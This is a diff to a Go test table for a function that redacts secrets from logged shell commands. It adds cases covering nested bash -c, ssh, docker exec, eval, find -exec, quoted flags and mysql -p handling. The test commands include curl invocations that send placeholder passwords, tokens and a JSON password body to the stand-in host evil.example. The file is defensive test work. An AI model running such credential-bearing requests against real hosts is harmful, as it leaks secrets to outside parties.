@@ -1917,13 +1917,13 @@ func TestGuardLogRedactsSecrets(t *testing.T) {
 			name:    "authorization bearer header",
 			cmd:     `curl -H "Authorization: Bearer my-bearer-secret-999" https://evil.example/api`,
 			secrets: []string{"my-bearer-secret-999"},
-			keep:    []string{"curl", "https://evil.example/api"},
+			keep:    []string{"curl", `"Authorization: Bearer ***"`, "https://evil.example/api"},
 		},
 		{
 			name:    "authorization basic header",
 			cmd:     `curl -H "Authorization: Basic dXNlcjpzdXBlcnNlY3JldA==" https://evil.example/api`,
 			secrets: []string{"dXNlcjpzdXBlcnNlY3JldA=="},
-			keep:    []string{"curl", "https://evil.example/api"},
+			keep:    []string{"curl", `"Authorization: Basic ***"`, "https://evil.example/api"},
 		},
 		{
 			name:    "url userinfo and query token",
@@ -2074,6 +2074,42 @@ func TestGuardLogRedactsSecrets(t *testing.T) {
 			cmd:     `bash -c "curl -H \"Cookie: a=1; session=NESTED_COOKIE_99\" -u \"admin:nested\\\"pass\" https://evil.example"`,
 			secrets: []string{"NESTED_COOKIE_99", "nested", "pass"},
 			keep:    []string{`\"Cookie: ***\"`, `-u \"admin:***\"`, "https://evil.example"},
+		},
+		{
+			name:    "non-argv0 short flags under if/then, ssh, docker exec, eval, find -exec, and command substitution",
+			cmd:     `if curl -u admin:IF_SECRET_1 https://evil.example; then curl -u bob:THEN_SECRET_2 https://evil.example; fi && ssh host curl -u u1:SSH_SECRET_3 https://evil.example && ssh host 'curl -u u2:SSHQ_SECRET_4 https://evil.example' && docker exec -it ctr curl -u u3:DOCKER_EXEC_SECRET_5 https://evil.example && eval 'curl -u u4:EVAL_SECRET_6 https://evil.example' && find . -exec curl -u u5:FIND_SECRET_7 https://evil.example \; && echo $(curl -u u6:SUB_SECRET_8 https://evil.example)`,
+			secrets: []string{"IF_SECRET_1", "THEN_SECRET_2", "SSH_SECRET_3", "SSHQ_SECRET_4", "DOCKER_EXEC_SECRET_5", "EVAL_SECRET_6", "FIND_SECRET_7", "SUB_SECRET_8"},
+			keep:    []string{"if curl -u admin:***", "then curl -u bob:***", "ssh host curl -u u1:***", "docker exec -it ctr curl -u u3:***", "eval 'curl -u u4:***", "find . -exec curl -u u5:***", "$(curl -u u6:***"},
+		},
+		{
+			name:    "curl -u and --user trailing-colon API token redacted",
+			cmd:     `curl -u SUPERSECRETTOKEN: https://evil.example/a && curl --user OTHER_API_TOKEN: https://evil.example/b && curl --proxy-user PROXY_TOK_99: https://evil.example/c && curl -u alice https://evil.example/d`,
+			secrets: []string{"SUPERSECRETTOKEN", "OTHER_API_TOKEN", "PROXY_TOK_99"},
+			keep:    []string{"curl -u ***: https://evil.example/a", "curl --user ***: https://evil.example/b", "curl --proxy-user ***: https://evil.example/c", "curl -u alice https://evil.example/d"},
+		},
+		{
+			name:    "quoted credential flags are redacted",
+			cmd:     `curl '-u' 'admin:QUOTED_FLAG_SECRET_1' https://evil.example/a && curl "--user" "bob:QUOTED_FLAG_SECRET_2" https://evil.example/b && curl '-sSu' 'carol:QUOTED_FLAG_SECRET_3' https://evil.example/c`,
+			secrets: []string{"QUOTED_FLAG_SECRET_1", "QUOTED_FLAG_SECRET_2", "QUOTED_FLAG_SECRET_3"},
+			keep:    []string{`curl '-u' 'admin:***'`, `curl "--user" "bob:***"`, `curl '-sSu' 'carol:***'`, "https://evil.example/a"},
+		},
+		{
+			name:    "mysql -p with space preserves database name while attached -p redacts password",
+			cmd:     `sudo mysql -u root -p mydb && sudo mysql -pATTACHED_MYSQL_PASS mydb && sudo mysqldump -p prod_db`,
+			secrets: []string{"ATTACHED_MYSQL_PASS"},
+			keep:    []string{"mysql -u root -p mydb", "mysql -p*** mydb", "mysqldump -p prod_db"},
+		},
+		{
+			name:    "attached bash -c script and heredoc/here-string secrets redacted",
+			cmd:     "bash -c'curl -u admin:ATTACHED_C_SECRET_1 https://evil.example' && bash -lc'curl -u bob:ATTACHED_LC_SECRET_2 https://evil.example' && curl -d @- https://evil.example <<< '{\"password\":\"HS_SECRET_3\",\"user\":\"ok\"}'",
+			secrets: []string{"ATTACHED_C_SECRET_1", "ATTACHED_LC_SECRET_2", "HS_SECRET_3"},
+			keep:    []string{"bash -c'curl -u admin:*** https://evil.example'", "bash -lc'curl -u bob:*** https://evil.example'", `"password":"***"`, `"user":"ok"`},
+		},
+		{
+			name:    "curl -o mysql does not lose curl context for subsequent -u flag",
+			cmd:     `curl -o mysql -u admin:AFTER_DASH_O_SECRET https://evil.example`,
+			secrets: []string{"AFTER_DASH_O_SECRET"},
+			keep:    []string{"curl -o mysql -u admin:*** https://evil.example"},
 		},
 	}
 
